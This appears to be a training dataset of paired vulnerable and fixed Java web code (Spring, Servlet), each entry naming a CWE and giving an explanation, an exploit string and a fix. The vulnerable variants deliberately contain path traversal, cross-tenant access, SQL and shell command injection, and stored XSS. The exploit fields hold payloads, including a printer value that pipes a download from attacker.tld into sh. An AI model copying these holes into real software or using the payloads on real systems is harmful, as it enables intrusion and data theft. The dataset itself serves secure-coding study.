@@ -1,0 +1,325 @@
+# Curated vulnerable / fixed pairs - Java core access-control and injection patterns (Spring, Servlet API).
+# `// VULN` marks the vulnerable line(s); markers are stripped before the code is used anywhere.
+
+- id: java-core-path-servlet-realpath
+  language: java
+  framework: servlet
+  cwe: CWE-22
+  severity: high
+  title: Servlet public leaflet download resolves a parameter without a containment check
+  vulnerable: |
+    @WebServlet("/leaflets/download")
+    public class LeafletServlet extends HttpServlet {
+        private static final Path LEAFLET_DIR = Path.of("/srv/site/public-leaflets");
+
+        private Path locate(String name) throws IOException {
+            return LEAFLET_DIR.resolve(name).toRealPath(); // VULN
+        }
+
+        @Override
+        protected void doGet(HttpServletRequest req, HttpServletResponse resp) throws IOException {
+            try {
+                Path file = locate(req.getParameter("name"));
+                resp.setContentType("application/pdf");
+                Files.copy(file, resp.getOutputStream());
+            } catch (NoSuchFileException e) {
+                resp.sendError(HttpServletResponse.SC_NOT_FOUND);
+            }
+        }
+    }
+  fixed: |
+    @WebServlet("/leaflets/download")
+    public class LeafletServlet extends HttpServlet {
+        private static final Path LEAFLET_DIR = Path.of("/srv/site/public-leaflets");
+
+        private Path locate(String name) throws IOException {
+            Path root = LEAFLET_DIR.toRealPath();
+            Path file = root.resolve(name).toRealPath();
+            if (!file.startsWith(root)) {
+                throw new NoSuchFileException(name);
+            }
+            return file;
+        }
+
+        @Override
+        protected void doGet(HttpServletRequest req, HttpServletResponse resp) throws IOException {
+            try {
+                Path file = locate(req.getParameter("name"));
+                resp.setContentType("application/pdf");
+                Files.copy(file, resp.getOutputStream());
+            } catch (NoSuchFileException e) {
+                resp.sendError(HttpServletResponse.SC_NOT_FOUND);
+            }
+        }
+    }
+  explanation: >-
+    toRealPath only canonicalizes the path; without a comparison against the root, ../ segments or an absolute
+    name still reach any readable file. Path.startsWith compares whole path elements, so a sibling folder
+    with the same prefix is rejected too.
+  exploit: >-
+    GET /leaflets/download?name=../../../../etc/passwd
+  fix: >-
+    Call toRealPath on both the root and the target, then require target.startsWith(root) on the Path objects.
+
+- id: java-core-idor-spring-shipment-tenant
+  language: java
+  framework: spring
+  cwe: CWE-639
+  severity: high
+  title: Spring JdbcClient shipment query ignores the tenant claim of the JWT
+  vulnerable: |
+    @RestController
+    @RequiredArgsConstructor
+    public class ShipmentController {
+        private final JdbcClient jdbcClient;
+
+        private Optional<Shipment> findShipment(long id) {
+            return jdbcClient.sql("SELECT id, carrier, destination FROM shipments WHERE id = :id") // VULN
+                .param("id", id)
+                .query(Shipment.class)
+                .optional();
+        }
+
+        @GetMapping("/api/shipments/{id}")
+        public Shipment show(@PathVariable long id, @AuthenticationPrincipal Jwt jwt) {
+            return findShipment(id)
+                .orElseThrow(() -> new ResponseStatusException(HttpStatus.NOT_FOUND));
+        }
+    }
+  fixed: |
+    @RestController
+    @RequiredArgsConstructor
+    public class ShipmentController {
+        private final JdbcClient jdbcClient;
+
+        private Optional<Shipment> findShipment(long id, String tenantId) {
+            return jdbcClient.sql("SELECT id, carrier, destination FROM shipments WHERE id = :id AND tenant_id = :tenant")
+                .param("id", id)
+                .param("tenant", tenantId)
+                .query(Shipment.class)
+                .optional();
+        }
+
+        @GetMapping("/api/shipments/{id}")
+        public Shipment show(@PathVariable long id, @AuthenticationPrincipal Jwt jwt) {
+            return findShipment(id, jwt.getClaimAsString("tenant_id"))
+                .orElseThrow(() -> new ResponseStatusException(HttpStatus.NOT_FOUND));
+        }
+    }
+  explanation: >-
+    The caller is authenticated, but the row is selected by id alone, so one tenant can read another tenant's
+    shipments. The named parameter prevents injection, not cross-tenant access.
+  exploit: >-
+    GET /api/shipments/5001 with a valid token issued to a different tenant
+  fix: >-
+    Add tenant_id to the WHERE clause and bind it from the verified token, never from a request parameter.
+
+- id: java-core-idor-servlet-address-owner
+  language: java
+  framework: servlet
+  cwe: CWE-639
+  severity: high
+  title: Servlet updates a delivery address without comparing its customer to the session
+  vulnerable: |
+    @Override
+    protected void doPost(HttpServletRequest req, HttpServletResponse resp) throws IOException {
+        HttpSession session = req.getSession(false);
+        if (session == null || session.getAttribute("customerId") == null) {
+            resp.sendError(HttpServletResponse.SC_UNAUTHORIZED);
+            return;
+        }
+        Address address = addressDao.findById(Long.parseLong(req.getParameter("addressId"))); // VULN
+        if (address == null) {
+            resp.sendError(HttpServletResponse.SC_NOT_FOUND);
+            return;
+        }
+        applyForm(address, req);
+        addressDao.update(address);
+        resp.setStatus(HttpServletResponse.SC_NO_CONTENT);
+    }
+
+    private void applyForm(Address address, HttpServletRequest req) {
+        address.setStreet(req.getParameter("street"));
+        address.setCity(req.getParameter("city"));
+    }
+  fixed: |
+    @Override
+    protected void doPost(HttpServletRequest req, HttpServletResponse resp) throws IOException {
+        HttpSession session = req.getSession(false);
+        if (session == null || session.getAttribute("customerId") == null) {
+            resp.sendError(HttpServletResponse.SC_UNAUTHORIZED);
+            return;
+        }
+        Address address = addressDao.findById(Long.parseLong(req.getParameter("addressId")));
+        if (address == null) {
+            resp.sendError(HttpServletResponse.SC_NOT_FOUND);
+            return;
+        }
+        if (!session.getAttribute("customerId").equals(address.getCustomerId())) {
+            resp.sendError(HttpServletResponse.SC_FORBIDDEN);
+            return;
+        }
+        applyForm(address, req);
+        addressDao.update(address);
+        resp.setStatus(HttpServletResponse.SC_NO_CONTENT);
+    }
+
+    private void applyForm(Address address, HttpServletRequest req) {
+        address.setStreet(req.getParameter("street"));
+        address.setCity(req.getParameter("city"));
+    }
+  explanation: >-
+    The session check proves that a customer is logged in, but the address id comes from the form and the
+    address owner is never compared with that customer.
+  exploit: >-
+    POST addressId=318&street=Attacker+Road+1&city=X while logged in as a customer who does not own address 318
+  fix: >-
+    Compare the loaded object's customer id with the id stored in the session and return 403 before updating.
+
+- id: java-core-sqli-jdbctemplate-order-by
+  language: java
+  framework: spring
+  cwe: CWE-89
+  severity: high
+  title: JdbcTemplate query binds the department but concatenates the sort column
+  vulnerable: |
+    @Repository
+    public class EmployeeRepository {
+        private final JdbcTemplate jdbc;
+
+        public EmployeeRepository(JdbcTemplate jdbc) {
+            this.jdbc = jdbc;
+        }
+
+        public List<Employee> findByDepartment(String department, String sort) {
+            String sql = "SELECT id, last_name, hired_on FROM employees WHERE department = ? ORDER BY " + sort; // VULN
+            return jdbc.query(sql, new DataClassRowMapper<>(Employee.class), department);
+        }
+    }
+
+    @GetMapping("/employees")
+    public List<Employee> list(@RequestParam String department,
+                               @RequestParam(defaultValue = "last_name") String sort) {
+        return employeeRepository.findByDepartment(department, sort);
+    }
+  fixed: |
+    @Repository
+    public class EmployeeRepository {
+        private static final Map<String, String> SORTS = Map.of("last_name", "last_name", "hired_on", "hired_on");
+        private final JdbcTemplate jdbc;
+
+        public EmployeeRepository(JdbcTemplate jdbc) {
+            this.jdbc = jdbc;
+        }
+
+        public List<Employee> findByDepartment(String department, String sort) {
+            String column = sort == null ? "last_name" : SORTS.getOrDefault(sort, "last_name");
+            String sql = "SELECT id, last_name, hired_on FROM employees WHERE department = ? ORDER BY " + column;
+            return jdbc.query(sql, new DataClassRowMapper<>(Employee.class), department);
+        }
+    }
+
+    @GetMapping("/employees")
+    public List<Employee> list(@RequestParam String department,
+                               @RequestParam(defaultValue = "last_name") String sort) {
+        return employeeRepository.findByDepartment(department, sort);
+    }
+  explanation: >-
+    Only the department is bound; the sort parameter is appended as SQL text and can carry an expression or
+    subquery. Concatenating a column taken from a constant map is safe because the request only picks a key.
+  exploit: >-
+    GET /employees?department=IT&sort=(CASE WHEN (SELECT COUNT(*) FROM users WHERE role='admin')>1 THEN id ELSE -id END)
+  fix: >-
+    Keep values in ? placeholders and map the sort key to a constant column name with a safe default.
+
+- id: java-core-cmd-spring-label-printer
+  language: java
+  framework: spring
+  cwe: CWE-78
+  severity: critical
+  title: Label printing passes the printer name through sh -c
+  vulnerable: |
+    private void sendToPrinter(String printer, Path label) throws IOException, InterruptedException {
+        String command = "lp -d " + printer + " " + label;
+        Process process = new ProcessBuilder("/bin/sh", "-c", command).start(); // VULN
+        if (process.waitFor() != 0) {
+            throw new ResponseStatusException(HttpStatus.BAD_GATEWAY, "printing failed");
+        }
+    }
+
+    @PreAuthorize("hasRole('WAREHOUSE_STAFF')")
+    @PostMapping("/parcels/{id}/label/print")
+    public ResponseEntity<Void> printLabel(@PathVariable long id, @RequestParam String printer)
+            throws IOException, InterruptedException {
+        sendToPrinter(printer, labelService.renderPdf(id));
+        return ResponseEntity.accepted().build();
+    }
+  fixed: |
+    private static final Pattern PRINTER = Pattern.compile("[A-Za-z0-9_][A-Za-z0-9_-]{0,63}");
+
+    private void sendToPrinter(String printer, Path label) throws IOException, InterruptedException {
+        if (!PRINTER.matcher(printer).matches()) {
+            throw new ResponseStatusException(HttpStatus.BAD_REQUEST, "unknown printer");
+        }
+        Process process = new ProcessBuilder("lp", "-d", printer, "--", label.toString()).start();
+        if (process.waitFor() != 0) {
+            throw new ResponseStatusException(HttpStatus.BAD_GATEWAY, "printing failed");
+        }
+    }
+
+    @PreAuthorize("hasRole('WAREHOUSE_STAFF')")
+    @PostMapping("/parcels/{id}/label/print")
+    public ResponseEntity<Void> printLabel(@PathVariable long id, @RequestParam String printer)
+            throws IOException, InterruptedException {
+        sendToPrinter(printer, labelService.renderPdf(id));
+        return ResponseEntity.accepted().build();
+    }
+  explanation: >-
+    ProcessBuilder gives no protection when the program it starts is a shell: sh -c parses the printer name
+    as part of the command line. Separate arguments keep it as data, and the pattern refuses a leading dash.
+  exploit: >-
+    POST /parcels/12/label/print with printer=office; curl http://attacker.tld/x | sh; #
+  fix: >-
+    Start the program directly with one argument per value and validate the value so it cannot look like an option.
+
+- id: java-core-xss-spring-ticket-html
+  language: java
+  framework: spring
+  cwe: CWE-79
+  severity: high
+  title: Spring controller returns an HTML fragment containing a stored ticket subject
+  vulnerable: |
+    @GetMapping(value = "/support/tickets/{id}/card", produces = MediaType.TEXT_HTML_VALUE)
+    @ResponseBody
+    public String ticketCard(@PathVariable long id, Principal principal) {
+        Ticket ticket = tickets.findByIdAndReporter(id, principal.getName())
+            .orElseThrow(() -> new ResponseStatusException(HttpStatus.NOT_FOUND));
+        return renderCard(ticket);
+    }
+
+    private String renderCard(Ticket ticket) {
+        return "<article class=\"ticket\"><h2>"
+            + ticket.getSubject() // VULN
+            + "</h2><p>Ticket no. " + ticket.getId() + "</p></article>";
+    }
+  fixed: |
+    @GetMapping(value = "/support/tickets/{id}/card", produces = MediaType.TEXT_HTML_VALUE)
+    @ResponseBody
+    public String ticketCard(@PathVariable long id, Principal principal) {
+        Ticket ticket = tickets.findByIdAndReporter(id, principal.getName())
+            .orElseThrow(() -> new ResponseStatusException(HttpStatus.NOT_FOUND));
+        return renderCard(ticket);
+    }
+
+    private String renderCard(Ticket ticket) {
+        return "<article class=\"ticket\"><h2>"
+            + HtmlUtils.htmlEscape(ticket.getSubject())
+            + "</h2><p>Ticket no. " + ticket.getId() + "</p></article>";
+    }
+  explanation: >-
+    A @ResponseBody string bypasses the template engine, so nothing escapes the stored subject before the
+    browser parses it as HTML. The numeric id cannot carry markup and needs no encoding.
+  exploit: >-
+    Get a ticket created with the subject <svg onload=alert(document.domain)> and open its card
+  fix: >-
+    Encode the text value with HtmlUtils.htmlEscape where it is written, or render it in an auto-escaping template.
